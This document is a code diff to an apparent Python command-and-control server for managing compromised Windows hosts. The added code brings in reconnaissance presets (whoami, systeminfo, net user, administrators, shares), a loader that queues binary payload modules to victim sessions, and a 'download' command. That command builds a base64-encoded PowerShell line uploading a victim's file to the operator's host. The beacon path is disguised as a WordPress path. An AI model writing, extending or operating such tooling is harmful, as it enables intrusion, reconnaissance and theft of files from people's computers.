@@ -23,6 +23,7 @@ PORT = 443
 CERT_FILE = 'cert.pem'
 KEY_FILE = 'key.pem'
 PAYLOAD_KEY_FILE = 'key' 
+DOMAIN = "192.168.1.66"
 
 SESSIONS = {}
 SESSION_COUNTER = 1
@@ -33,9 +34,34 @@ BEACON_PATH = '/share/wp-content/files/'
 RESULTS_PATH = '///results'
 UPLOAD_PATH = '/post/data/upload'
 INDEX_FILE = 'index.html'
+MODULES_DIR = 'modules'
 PROMPT = "[medium_purple1]mouse > [/]"
 PROMPT_ACTIVE = False
 LAST_CMD = ""
+MODULES = {}
+
+PRESETS = {
+    'ppid': 'powershell -nop -c "$a=Get-CimInstance Win32_Process;$m=$a|?{$_.ProcessId -eq $PID};$c=$a|?{$_.ProcessId -eq $m.ParentProcessId};$h=$a|?{$_.ProcessId -eq $c.ParentProcessId};$h.Name+\' PID:\'+[string]$h.ProcessId"',
+    'info': 'hostname & whoami & systeminfo | findstr /B /C:"OS Name" /C:"OS Version" /C:"System Type"',
+    'ps': 'tasklist',
+    'netstat': 'netstat -ano',
+    'env': 'set',
+    'drives': 'fsutil fsinfo drives',
+    'ip': 'ipconfig',
+    'users': 'net user',
+    'admins': 'net localgroup administrators',
+    'shares': 'net share',
+    'arp': 'arp -a',
+}
+
+def load_modules():
+    MODULES.clear()
+    if not os.path.isdir(MODULES_DIR):
+        return
+    for f in os.listdir(MODULES_DIR):
+        if f.endswith('.bin'):
+            name = f[:-4].lower()
+            MODULES[name] = os.path.join(MODULES_DIR, f)
 
 
 class Session:
@@ -45,7 +71,7 @@ class Session:
         self.last_checkin = time.time()
         self.task_queue = []
         self.cmd_queue = []
-        self.mode = 'ps'
+        self.mode = 'raw'
 
     def checkin(self):
         self.last_checkin = time.time()
@@ -220,8 +246,17 @@ class C2Handler(http.server.SimpleHTTPRequestHandler):
     def log_message(self, format, *args):
         pass
 
+COMMANDS = ['sessions', 'use', 'back', 'mode', 'modules', 'task', 'download', 'help', 'q']
+
+def completer(text, state):
+    options = [c for c in COMMANDS + list(PRESETS.keys()) + list(MODULES.keys()) if c.startswith(text)]
+    return options[state] if state < len(options) else None
+
 def command_input_thread():
     global PROMPT_ACTIVE, LAST_CMD, CURRENT_SESSION_ID, PROMPT
+    readline.set_completer(completer)
+    readline.parse_and_bind('tab: complete')
+    readline.set_completer_delims(' ')
     print()
     while True:
         try:
@@ -239,6 +274,20 @@ def command_input_thread():
             if base_cmd == 'q':
                 console.print("[*] Shutting down...", style="red")
                 os._exit(0)
+
+            elif base_cmd == 'help':
+                console.print("[grey74]  sessions          - list sessions[/]")
+                console.print("[grey74]  use <id>          - select session[/]")
+                console.print("[grey74]  back              - deselect session[/]")
+                console.print("[grey74]  mode (raw/ps)     - get/set command mode[/]")
+                console.print("[grey74]  modules           - list available modules[/]")
+                console.print("[grey74]  task <file>       - queue a .bin file by path[/]")
+                console.print("[grey74]  download <path>   - exfil a remote file[/]")
+                console.print(f"[grey74]  presets: {', '.join(sorted(PRESETS.keys()))}[/]")
+                if MODULES:
+                    console.print(f"[grey74]  modules: {', '.join(sorted(MODULES.keys()))}[/]")
+                console.print("[grey74]  q                 - quit[/]")
+                continue
             
             elif base_cmd == 'sessions':
                 table = Table()
@@ -273,6 +322,21 @@ def command_input_thread():
                 PROMPT = "[medium_purple1]mouse > [/]"
                 continue
 
+            elif base_cmd == 'modules':
+                load_modules()
+                if not MODULES:
+                    console.print("[-] No modules found in modules/", style="red")
+                else:
+                    table = Table()
+                    table.add_column("Module", style="sky_blue2")
+                    table.add_column("File", style="grey74")
+                    table.add_column("Size", style="plum3", justify="right")
+                    for name, path in sorted(MODULES.items()):
+                        sz = os.path.getsize(path)
+                        table.add_row(name, os.path.basename(path), f"{sz} bytes")
+                    console.print(table)
+                continue
+
             elif base_cmd == 'mode':
                 if CURRENT_SESSION_ID is None:
                     console.print("[-] No session selected.", style="red")
@@ -295,6 +359,18 @@ def command_input_thread():
             
             session = SESSIONS[CURRENT_SESSION_ID]
 
+            if base_cmd in MODULES:
+                mod_path = MODULES[base_cmd]
+                session.task_queue.append(mod_path)
+                console.print(f"[+] Queued module: {base_cmd} ({mod_path})", style="sky_blue2")
+                continue
+
+            if base_cmd in PRESETS:
+                preset_cmd = PRESETS[base_cmd]
+                session.cmd_queue.append(preset_cmd)
+                console.print(f"[+] Queued: {base_cmd}", style="sky_blue2")
+                continue
+
             if base_cmd == 'task':
                 if len(cmd) > 5:
                     task_file = cmd[5:].strip()
@@ -313,7 +389,7 @@ def command_input_thread():
                         f'$b=[System.IO.File]::ReadAllBytes($p); '
                         f'$wc=New-Object System.Net.WebClient; '
                         f'$wc.Headers.Add("X-File-Name", [System.IO.Path]::GetFileName($p)); '
-                        f'$wc.UploadData("https://docs-share.org{UPLOAD_PATH}", $b)'
+                        f'$wc.UploadData("https://{DOMAIN}{UPLOAD_PATH}", $b)'
                     )
                     
                     encoded_cmd = base64.b64encode(raw_ps.encode('utf-16le')).decode('utf-8')
@@ -363,6 +439,8 @@ def _make_ssl_context(cert, key):
     return ctx
 
 def run():
+    load_modules()
+
     server_address = (HOST, PORT)
     httpd = C2Server(server_address, C2Handler)
     
